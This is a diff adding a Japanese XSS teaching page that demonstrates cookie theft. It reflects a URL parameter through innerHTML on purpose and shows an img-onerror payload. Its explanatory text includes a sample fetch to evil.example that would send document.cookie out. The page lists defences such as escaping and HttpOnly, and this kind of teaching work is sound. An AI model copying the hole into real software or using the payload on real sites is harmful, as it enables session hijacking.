@@ -1,0 +1,70 @@
+<!doctype html>
+<html lang="ja">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Cookie Theft Demo</title>
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+<header></header>
+<main>
+  <h1>5. Cookie 窃取デモ</h1>
+  <p class="mode"></p>
+  <p>XSS が「alert が出るだけ」ではない理由を体感するページです。
+     このページを開くと、ダミーの <code>session_id</code> Cookie がセットされます。</p>
+
+  <div class="panel">
+    <p>あなたの (ダミー) セッション: <code id="cookieView"></code></p>
+    <p>プロフィール表示 (<code>?bio=</code> の内容が反映されます):</p>
+    <div class="output" id="bio"></div>
+  </div>
+
+  <div class="panel">
+    <h3>攻撃者のログ (実際は攻撃者のサーバーに送られる)</h3>
+    <p><small>このデモでは外部送信はせず、同じページ内の「偽サーバー」に記録するだけです。</small></p>
+    <pre id="attackerLog">(まだ何も盗まれていません)</pre>
+  </div>
+
+  <div class="panel">
+    <h3>試してみる</h3>
+    <p><a id="attackLink" href="#">罠リンクを開く</a> — 被害者がこのリンクをクリックした想定です。</p>
+    <p>中身のペイロード:</p>
+    <pre>&lt;img src=x onerror="stealCookie(document.cookie)"&gt;</pre>
+    <p><small>本物の攻撃では <code>stealCookie</code> の代わりに
+      <code>fetch('https://evil.example/?c='+document.cookie)</code> のように外部送信されます。
+      盗まれたセッション ID を使えば、攻撃者は被害者としてログインできてしまいます。</small></p>
+    <h3>対策</h3>
+    <ul>
+      <li>出力時のエスケープ (安全モードで確認)</li>
+      <li>セッション Cookie に <code>HttpOnly</code> を付ける → JavaScript から <code>document.cookie</code> で読めなくなる
+        (HttpOnly はサーバーの <code>Set-Cookie</code> ヘッダーでしか付けられないので、この静的デモでは再現できません)</li>
+    </ul>
+  </div>
+</main>
+<script src="common.js"></script>
+<script>
+  // ダミーのセッション Cookie
+  if (!document.cookie.includes("session_id=")) {
+    document.cookie = "session_id=" + Math.random().toString(36).slice(2) + "; path=/";
+  }
+  document.getElementById("cookieView").textContent = document.cookie;
+
+  // 「攻撃者のサーバー」の代わり
+  window.stealCookie = (c) => {
+    const log = document.getElementById("attackerLog");
+    const line = `[${new Date().toLocaleTimeString()}] 🕵️ 盗まれた Cookie: ${c}`;
+    log.textContent = log.textContent.startsWith("(") ? line : log.textContent + "\n" + line;
+  };
+
+  const bio = new URLSearchParams(location.search).get("bio") ?? "よろしくお願いします！";
+  const bioEl = document.getElementById("bio");
+  if (SAFE) bioEl.textContent = bio;
+  else bioEl.innerHTML = bio; // ❌ 脆弱
+
+  const link = new URL(location.href);
+  link.searchParams.set("bio", `<img src=x onerror="stealCookie(document.cookie)">`);
+  document.getElementById("attackLink").href = link.href;
+</script>
+</body>
+</html>
